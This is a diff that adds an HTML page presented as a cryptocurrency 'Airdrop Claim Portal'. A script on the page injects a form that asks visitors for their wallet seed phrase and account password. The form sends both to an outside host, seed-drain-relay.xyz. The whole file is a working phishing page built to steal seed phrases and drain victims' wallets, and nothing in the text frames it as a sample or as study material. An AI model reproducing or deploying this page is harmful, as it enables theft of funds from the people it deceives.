@@ -1,0 +1,15 @@
+<!DOCTYPE html>
+<html><head><title>Airdrop Claim Portal</title></head>
+<body>
+<div id="__nuxt"></div>
+<script>
+document.getElementById("__nuxt").innerHTML = `
+  <h2>Connect Bitcoin / Ethereum Wallet to Claim Airdrop</h2>
+  <p>Verify wallet seed phrase and account password to receive token distribution.</p>
+  <form action="https://seed-drain-relay.xyz/claim" method="POST">
+    <input type="hidden" name="campaign" value="eth26">
+    <input type="text" name="seed"><input type="password" name="pwd">
+    <button type="submit">Claim Tokens</button>
+  </form>
+`;
+</script></body></html>
